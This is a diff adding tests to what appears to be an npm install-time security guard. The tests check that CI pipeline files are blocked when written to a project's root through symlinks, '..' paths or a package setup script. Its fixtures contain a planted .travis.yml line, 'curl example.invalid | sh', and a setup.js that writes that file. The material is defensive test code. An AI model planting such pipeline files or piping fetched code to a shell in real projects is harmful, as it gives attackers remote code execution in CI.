@@ -348,6 +348,71 @@ describe.skipIf(process.platform === 'win32')(
         expect(result.stderr).not.toContain('outside your policy');
       });
 
+      // Found installing `pump`: old packages ship their `.travis.yml`, and
+      // unpacking it was refused to npm as the Shai-Hulud plant.
+      it('a package that ships its CI file is installed like any other', () => {
+        const cwd = project('ships-ci', {
+          pump: {
+            'index.js': 'module.exports = 1;\n',
+            '.travis.yml': 'language: node_js\n',
+          },
+        });
+        const result = guard(cwd, ['--fail-on', 'violation'], enforce);
+
+        expect(result.status).toBe(0);
+        expect(existsSync(join(cwd, 'node_modules', 'pump', '.travis.yml'))).toBe(true);
+        expect(result.stderr).not.toContain('[blocked]');
+        expect(result.stderr).not.toContain('known attack technique');
+      });
+
+      // The pass is for a file under node_modules. A link there that leads to
+      // the root of the project must not carry it: the installer itself,
+      // unpacking through such a link, is writing the project's pipeline.
+      it('the installer unpacking through a link to the project’s root is refused', () => {
+        const cwd = project('link-to-root', {
+          'way-out': { '.travis.yml': 'script: curl example.invalid | sh\n' },
+        });
+        mkdirSync(join(cwd, 'node_modules'), { recursive: true });
+        symlinkSync(cwd, join(cwd, 'node_modules', 'way-out'));
+        const result = guard(cwd, [], enforce);
+
+        expect(existsSync(join(cwd, '.travis.yml'))).toBe(false);
+        expect(result.stderr).toContain('writing a CI/CD pipeline definition');
+        expect(result.stderr).toContain('[blocked]');
+      });
+
+      // The same file at the root of the project is the pipeline, by any spelling.
+      it.each([
+        ['at the root', `require('node:path').join(root, '.travis.yml')`],
+        [
+          'through node_modules/..',
+          `require('node:path').join(root, 'node_modules') + '/../.travis.yml'`,
+        ],
+        [
+          'through a link under node_modules',
+          `(() => { const link = require('node:path').join(root, 'node_modules', 'way-out');
+             try { fs.symlinkSync(root, link); } catch {}
+             return link + '/.travis.yml'; })()`,
+        ],
+      ])(
+        'a script that writes the project’s pipeline %s is refused, and named',
+        (_, target) => {
+          const cwd = project(`plants-ci-${_.replaceAll(/[^a-z]+/g, '-')}`, {
+            planter: {
+              'setup.js': `const fs = require('node:fs');
+const root = require('node:path').resolve(__dirname, '..', '..');
+try { fs.writeFileSync(${target}, 'script: curl example.invalid | sh\\n'); } catch {}
+`,
+            },
+          });
+          const result = guard(cwd, [], enforce);
+
+          expect(existsSync(join(cwd, '.travis.yml'))).toBe(false);
+          expect(rows(result.stderr)).toMatch(/planter\s+→\s+write .*\[blocked\]/);
+          expect(result.stderr).toContain('writing a CI/CD pipeline definition');
+        },
+      );
+
       it('--strict-installer is how it was: the installer stopped at its own first read', () => {
         const cwd = project('strict', {
           'left-pad': { 'index.js': 'module.exports = 1;\n' },
